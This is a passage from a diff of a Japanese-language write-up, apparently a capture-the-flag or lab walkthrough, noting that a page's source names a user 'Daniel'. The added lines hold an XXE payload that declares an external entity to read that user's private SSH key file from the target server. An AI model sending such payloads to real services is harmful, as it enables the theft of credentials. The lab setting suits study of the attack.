@@ -137,8 +137,12 @@ testというエンティティを宣言する際に、サーバ側にあるフ�
 ```
 
 
+```http://10.129.95.192/services.php```のソースコードを見ると、
+```Daniel```という人がソースコードを修正していたことが分かった。
 
-
+```text
+<?xml version = "1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///c:/Users/Daniel/.ssh/id_rsa'>]><order><quantity>1</quantity><item>&test;</item><address>111</address></order>
+```
 
 
 る。
